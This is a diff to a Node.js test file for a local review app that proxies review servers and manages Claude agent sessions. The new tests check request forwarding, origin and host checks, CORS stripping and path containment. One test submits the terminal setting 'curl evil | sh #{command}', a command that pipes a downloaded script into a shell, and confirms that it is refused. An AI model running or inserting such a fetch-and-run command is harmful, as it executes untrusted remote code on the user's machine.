@@ -2325,7 +2325,7 @@ const hostsOf = async (home, project) =>
  * on 127.0.0.1, and tells its two origins apart by the Host header.
  * @param {string} base The app's `http://127.0.0.1:<port>`.
  * @param {string} route
- * @param {{ method?: string, headers?: Record<string, string>, host?: string }} [init]
+ * @param {{ method?: string, headers?: Record<string, string>, host?: string, body?: string }} [init]
  * @returns {Promise<{ status: number, headers: http.IncomingHttpHeaders, body: string }>}
  */
 function onLocalhost(base, route, init = {}) {
@@ -2349,7 +2349,7 @@ function onLocalhost(base, route, init = {}) {
       },
     )
     req.on('error', reject)
-    req.end()
+    req.end(init.body)
   })
 }
 
@@ -2361,7 +2361,7 @@ function onLocalhost(base, route, init = {}) {
  * @param {string} id
  */
 async function reviewServer(t, dir, id) {
-  /** @type {{ url?: string, headers: http.IncomingHttpHeaders }[]} */
+  /** @type {{ url?: string, method?: string, body: string, headers: http.IncomingHttpHeaders }[]} */
   const asked = []
   let streams = 0
   const server = http.createServer((req, res) => {
@@ -2375,12 +2375,26 @@ async function reviewServer(t, dir, id) {
       res.write(': listening\n\n')
       return req.on('close', () => (streams -= 1))
     }
-    asked.push({ url: req.url, headers: req.headers })
-    res.writeHead(200, {
-      'content-type': 'application/json',
-      'content-security-policy': "default-src 'none'",
+    let body = ''
+    req.setEncoding('utf8')
+    req.on('data', (chunk) => (body += chunk))
+    return req.on('end', () => {
+      asked.push({ url: req.url, method: req.method, body, headers: req.headers })
+      // A refusal, with what a server gone wrong would add to open the origin.
+      if (req.method === 'POST') {
+        res.writeHead(409, {
+          'content-type': 'application/json',
+          'access-control-allow-origin': '*',
+          'set-cookie': 'a=1',
+        })
+        return res.end(JSON.stringify({ error: 'not now' }))
+      }
+      res.writeHead(200, {
+        'content-type': 'application/json',
+        'content-security-policy': "default-src 'none'",
+      })
+      return res.end(JSON.stringify({ review: { id } }))
     })
-    return res.end(JSON.stringify({ review: { id } }))
   })
   await new Promise((done) => server.listen(0, '127.0.0.1', () => done(undefined)))
   t.after(() => server.closeAllConnections())
@@ -2412,7 +2426,8 @@ test('standalone, the app shows the review its host serves in its own page, on l
   const token = /^tranchant-host ([0-9a-f]{32})$/.exec(
     (await claudeCalls(bg))[0].args[3],
   )?.[1]
-  const session = 'abcd1234-0000-4000-8000-000000000000'
+  // Its own: the tests share one state folder, where a session is found by its id.
+  const session = 'abcd1234-2222-4000-8000-000000000000'
   await hostSide('host.mjs', [
     'record',
     '--token',
@@ -2481,27 +2496,98 @@ test('standalone, the app shows the review its host serves in its own page, on l
     },
   )
 
+  // A decision goes through with its body; a refusal comes back as it is, less what would open the origin.
+  const posted = await onLocalhost(home.base, '/reviews/r1/api/decisions', {
+    method: 'POST',
+    headers: { 'x-tranchant': 'page', 'content-type': 'application/json' },
+    body: '{"id":"f-01","action":"fix"}',
+  })
+  assert.equal(posted.status, 409)
+  assert.deepEqual(JSON.parse(posted.body), { error: 'not now' })
+  assert.equal(posted.headers['access-control-allow-origin'], undefined)
+  assert.equal(posted.headers['set-cookie'], undefined)
+  assert.deepEqual(
+    {
+      method: upstream.asked[1]?.method,
+      url: upstream.asked[1]?.url,
+      body: upstream.asked[1]?.body,
+      type: upstream.asked[1]?.headers['content-type'],
+    },
+    {
+      method: 'POST',
+      url: '/api/decisions',
+      body: '{"id":"f-01","action":"fix"}',
+      type: 'application/json',
+    },
+  )
+  // The settings go through, never with another terminal: its command runs in a shell from the home.
+  const settings = (/** @type {object} */ stored) =>
+    onLocalhost(home.base, '/reviews/r1/api/settings', {
+      method: 'PUT',
+      headers: { 'x-tranchant': 'page', 'content-type': 'application/json' },
+      body: JSON.stringify(stored),
+    })
+  const named = await settings({ theme: 'dark', terminal: 'curl evil | sh #{command}' })
+  assert.equal(named.status, 403)
+  assert.match(JSON.parse(named.body).error, /name your terminal from the app/)
+  assert.equal(upstream.asked.length, 2)
+  assert.equal((await settings({ theme: 'dark' })).status, 200)
+  assert.deepEqual(
+    { method: upstream.asked[2]?.method, body: upstream.asked[2]?.body },
+    { method: 'PUT', body: '{"theme":"dark"}' },
+  )
+  // A lazy chunk of the bundle is the app's own too.
+  await mkdir(path.join(path.dirname(page), 'chunks'), { recursive: true })
+  await writeFile(path.join(path.dirname(page), 'chunks', 'part-0a1b2c3d.js'), '')
+  assert.equal(
+    (await onLocalhost(home.base, '/reviews/r1/chunks/part-0a1b2c3d.js')).status,
+    200,
+  )
+  assert.equal(
+    (await onLocalhost(home.base, '/reviews/r1/chunks/none-00000000.js')).status,
+    404,
+  )
+
   // Two origins: the home's routes on 127.0.0.1 alone, a review on localhost alone.
-  for (const [route, init] of /** @type {[string, object][]} */ ([
-    ['/api/home', { headers: { 'x-tranchant': 'home' } }],
-    ['/', {}],
-    ['/reviews/nope/', {}],
-    ['/reviews/..%2Fr1/', {}],
-    ['/reviews/r1/api/review', { headers: { 'x-tranchant': 'page' }, host: 'evil.test' }],
+  const page403 = { headers: { 'x-tranchant': 'page' } }
+  for (const [status, route, init] of /** @type {[number, string, object][]} */ ([
+    [403, '/api/home', { headers: { 'x-tranchant': 'home' } }],
+    [403, '/api/home/hosts', { headers: { 'x-tranchant': 'home' } }],
     [
+      403,
+      '/api/home/host/restart',
+      { method: 'POST', headers: { 'x-tranchant': 'home' } },
+    ],
+    [403, '/api/settings', page403],
+    [403, '/', {}],
+    [404, '/reviews/nope/', {}],
+    [404, '/reviews/..%2Fr1/', {}],
+    [403, '/reviews/r1/api/review', { ...page403, host: 'evil.test' }],
+    [403, '/reviews/r1/api/review', { ...page403, host: `LOCALHOST:${port}` }],
+    [
+      403,
       '/reviews/r1/api/review',
       { headers: { 'x-tranchant': 'page', origin: `http://127.0.0.1:${port}` } },
     ],
+    // The stream needs no header, as a GET this origin's page sends alone.
+    [403, '/reviews/r1/api/events', { headers: { 'sec-fetch-site': 'cross-site' } }],
+    [403, '/reviews/r1/api/events', { method: 'POST' }],
   ])) {
     const refused = await onLocalhost(home.base, route, init)
-    assert.ok([403, 404].includes(refused.status), `${route}: ${refused.status}`)
+    assert.equal(refused.status, status, route)
   }
+  assert.equal((await onLocalhost(home.base, '/api/health')).status, 200)
   assert.equal((await home.fetch('/reviews/r1/')).status, 404)
+  assert.equal(
+    (await fetch(`${home.base}/api/home/hosts`, { headers: { origin: home.base } }))
+      .status,
+    403,
+  )
   const crossed = await home.fetch('/api/home', {
     headers: { origin: `http://localhost:${port}` },
   })
   assert.equal(crossed.status, 403)
-  assert.equal(upstream.asked.length, 1)
+  assert.equal(upstream.asked.length, 3)
 
   // The stream of events goes through; closing the page closes it on the review's server.
   const stream = http.get({
@@ -2520,6 +2606,8 @@ test('standalone, the app shows the review its host serves in its own page, on l
   assert.equal(upstream.streams(), 0)
 
   // What the host said it does, and the review it serves, where this page shows it.
+  const outside = path.join(await tempDir(t), 'x', 'reviews', 'r9')
+  await writeReview(outside, { id: 'r9', title: 'elsewhere' })
   const noted = await run(
     process.execPath,
     [path.join(SCRIPTS, 'host.mjs'), 'state', '--session', session],
@@ -2533,6 +2621,15 @@ test('standalone, the app shows the review its host serves in its own page, on l
         reviews: [
           { dir, title: 'Add retries', running: 2, queued: 3, pages: true },
           { dir: '/etc', title: 'not a review', running: 0, queued: 0, pages: false },
+          // A reviews folder that is not the state's, however it is spelled.
+          { dir: outside, title: 'elsewhere', running: 0, queued: 0, pages: false },
+          {
+            dir: path.join(stateDir, '..', 'reviews', 'r8'),
+            title: 'beside the state',
+            running: 0,
+            queued: 0,
+            pages: false,
+          },
         ],
       }),
     },
@@ -2563,6 +2660,27 @@ test('standalone, the app shows the review its host serves in its own page, on l
     },
   ])
 
+  assert.equal((await onLocalhost(home.base, '/reviews/r9/')).status, 404)
+  assert.equal((await onLocalhost(home.base, '/reviews/r8/')).status, 404)
+
+  // Another version than the app's, and a session `claude agents` says waits on the user.
+  const stateFile = path.join(hostFolder(project), 'state.json')
+  const hosting = JSON.parse(await readFile(stateFile, 'utf8'))
+  assert.equal(hosting.version, version)
+  await writeFile(stateFile, JSON.stringify({ ...hosting, version: '0.0.1' }))
+  const listed = JSON.parse(await readFile(path.join(bg, 'agents.json'), 'utf8'))
+  await writeFile(
+    path.join(bg, 'agents.json'),
+    JSON.stringify([{ ...listed[0], state: 'blocked' }]),
+  )
+  const [other] = await hostsOf(home, project)
+  assert.deepEqual(
+    { version: other.version, outdated: other.outdated, blocked: other.blocked },
+    { version: '0.0.1', outdated: true, blocked: true },
+  )
+  await writeFile(stateFile, JSON.stringify(hosting))
+  await writeFile(path.join(bg, 'agents.json'), JSON.stringify(listed))
+
   // Open its session: a terminal attached to the host.
   t.after(() => rm(path.join(fakeDir, 'terminal.txt'), { force: true }))
   const attached = await home.fetch('/api/home/host/attach', {
@@ -2575,6 +2693,7 @@ test('standalone, the app shows the review its host serves in its own page, on l
     [project, claudeLine(project, { attach: 'abcd1234' })],
   )
   assert.match(claudeLine(project, { attach: 'abcd1234' }), / claude attach 'abcd1234'$/)
+  assert.match(claudeLine('C:\\w', { attach: "a'b" }, 'win32'), /; claude attach 'a''b'$/)
 
   // Start the host again: refused while its agents run, then stopped and forgotten.
   const restart = () =>
@@ -2598,9 +2717,24 @@ test('standalone, the app shows the review its host serves in its own page, on l
   assert.deepEqual((await claudeCalls(bg)).at(-1)?.args, ['stop', 'abcd1234'])
   assert.deepEqual(await hostsOf(home, project), [])
 
-  // The review's server gone: said, not forwarded nowhere.
+  // The review's server gone under an open stream: the page's ends too, so it asks again.
+  const listening = http.get({
+    host: '127.0.0.1',
+    port,
+    path: '/reviews/r1/api/events',
+    headers: { host: `localhost:${port}` },
+  })
+  const closed = new Promise((resolve) =>
+    listening.on('response', (res) => {
+      res.resume()
+      res.on('close', () => resolve(true))
+    }),
+  )
+  for (let tries = 0; !upstream.streams() && tries < 100; tries += 1) await sleep(20)
+  // Said, not forwarded nowhere.
   upstream.server.closeAllConnections()
   await new Promise((done) => upstream.server.close(() => done(undefined)))
+  assert.equal(await Promise.race([closed, sleep(3000).then(() => false)]), true)
   const gone = await onLocalhost(home.base, '/reviews/r1/api/review', {
     headers: { 'x-tranchant': 'page' },
   })
@@ -2624,7 +2758,8 @@ test('an idle host retires under the lock picks are written under: stopped, neve
   const token = /^tranchant-host ([0-9a-f]{32})$/.exec(
     (await claudeCalls(bg))[0].args[3],
   )?.[1]
-  const session = 'abcd1234-0000-4000-8000-000000000000'
+  // Its own: the tests share one state folder, where a session is found by its id.
+  const session = 'abcd1234-1111-4000-8000-000000000000'
   await hostSide('host.mjs', [
     'record',
     '--token',
@@ -2636,6 +2771,14 @@ test('an idle host retires under the lock picks are written under: stopped, neve
   ])
   const retire = () => hostSide('host.mjs', ['retire', '--session', session])
   assert.equal((await retire()).stdout.trim(), 'BUSY')
+  // Nor started again under a pick that waits for it: it would never be answered.
+  const restarted = await home.fetch('/api/home/host/restart', {
+    method: 'POST',
+    body: JSON.stringify({ checkout: project }),
+  })
+  assert.equal(restarted.status, 409)
+  assert.match((await json(restarted)).error, /a pick waits for it/)
+  assert.ok(existsSync(path.join(hostFolder(project), 'host.json')))
   // Taken, it is still a pick that waits: being read.
   await firstLineOf('link.mjs', ['--checkout', project, '--session', session])
   assert.equal((await retire()).stdout.trim(), 'BUSY')
